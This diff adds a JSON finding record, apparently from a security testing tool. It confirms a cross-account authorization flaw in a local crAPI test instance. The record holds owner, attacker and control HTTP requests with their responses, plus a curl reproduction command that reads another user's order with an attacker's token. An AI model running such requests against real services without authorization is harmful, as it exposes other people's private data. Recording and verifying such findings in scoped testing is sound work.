@@ -1,0 +1,106 @@
+{
+  "kind": "kestrel.finding/1",
+  "id": "ui-2157edc3",
+  "title": "BOLA: cross-user read by uuid",
+  "created_at": "2026-11-25T14:23:57+00:00",
+  "verdict": "CONFIRMED",
+  "asset": {
+    "target": "http://127.0.0.1:8888",
+    "component": "/workshop/api/shop/orders/1"
+  },
+  "scope": {
+    "program": "crapi-local",
+    "in_scope_hosts": [
+      "127.0.0.1"
+    ],
+    "authorized_by": "reconflow ui",
+    "asserted_at": "2026-11-25T14:23:57+00:00"
+  },
+  "claims": [
+    {
+      "claim": "attacker reads another user's object",
+      "observed": "{\"order\":{\"id\":1,\"user\":{\"email\":\"adam007@example.com\",\"number\":\"9876895423\"},\"product\":{\""
+    },
+    {
+      "claim": "body is identical to the owner's",
+      "observed": "replay comparison, match mode=auto"
+    }
+  ],
+  "evidence": {
+    "requests": [
+      {
+        "role": "owner",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/workshop/api/shop/orders/1",
+        "status": 200,
+        "http_exchange_id": "ex-7e2f7cecaddb",
+        "response_excerpt": "{\"order\":{\"id\":1,\"user\":{\"email\":\"adam007@example.com\",\"number\":\"9876895423\"},\"product\":{\"id\":1,\"name\":\"Seat\",\"price\":\"10.00\",\"image_url\":\"images/seat.svg\"},\"quantity\":2,\"status\":\"delivered\",\"transact",
+        "response_sha256": "f184d51888566a25bee7a099eaa242421920c0295fdca938d46c2833be9ee7d5"
+      },
+      {
+        "role": "attacker",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/workshop/api/shop/orders/1",
+        "status": 200,
+        "http_exchange_id": "ex-944fa08f387f",
+        "response_excerpt": "{\"order\":{\"id\":1,\"user\":{\"email\":\"adam007@example.com\",\"number\":\"9876895423\"},\"product\":{\"id\":1,\"name\":\"Seat\",\"price\":\"10.00\",\"image_url\":\"images/seat.svg\"},\"quantity\":2,\"status\":\"delivered\",\"transact",
+        "response_sha256": "f184d51888566a25bee7a099eaa242421920c0295fdca938d46c2833be9ee7d5"
+      },
+      {
+        "role": "attacker-replay",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/workshop/api/shop/orders/1",
+        "status": 200,
+        "http_exchange_id": "ex-64f1d2488abd",
+        "response_excerpt": "{\"order\":{\"id\":1,\"user\":{\"email\":\"adam007@example.com\",\"number\":\"9876895423\"},\"product\":{\"id\":1,\"name\":\"Seat\",\"price\":\"10.00\",\"image_url\":\"images/seat.svg\"},\"quantity\":2,\"status\":\"delivered\",\"transact",
+        "response_sha256": "f184d51888566a25bee7a099eaa242421920c0295fdca938d46c2833be9ee7d5"
+      },
+      {
+        "role": "control",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/workshop/api/shop/orders/139093592",
+        "status": 500,
+        "http_exchange_id": "ex-e53b791327db",
+        "response_excerpt": "<!doctype html>\n<html lang=\"en\">\n<head>\n  <title>Server Error (500)</title>\n</head>\n<body>\n  <h1>Server Error (500)</h1><p></p>\n</body>\n</html>",
+        "response_sha256": "fd62a53afdd49595ccd111b6ac06466a1690e7c8da4aeb0e884b5e0f4e937624"
+      }
+    ],
+    "runtime": [
+      {
+        "command": "http://127.0.0.1:8888/workshop/api/shop/orders/1",
+        "observed": "HTTP 200 (run 1)"
+      },
+      {
+        "command": "http://127.0.0.1:8888/workshop/api/shop/orders/1",
+        "observed": "HTTP 200 (run 2)"
+      }
+    ]
+  },
+  "controls": [
+    {
+      "name": "same-shape random id",
+      "expected": "not 200",
+      "observed": "HTTP 500"
+    }
+  ],
+  "reproduction": {
+    "runs": 2,
+    "stability": "2/2",
+    "command": "curl -x http://127.0.0.1:8081 -H 'Authorization: Bearer $ATTACKER' http://127.0.0.1:8888/workshop/api/shop/orders/1",
+    "steps": [
+      "login as attacker",
+      "GET the victim uuid"
+    ]
+  },
+  "impact": {
+    "data": "object readable across accounts",
+    "who": "any authenticated user",
+    "cwe": "CWE-639",
+    "cvss": "5.3"
+  },
+  "kill_criteria": [
+    "attacker arm not 200",
+    "control arm returns 200"
+  ],
+  "packet_sha256": "2d5e80f5c45ec4f046a0497397b03ea1a2a446da903300916aa03c1c6d1adbc7"
+}
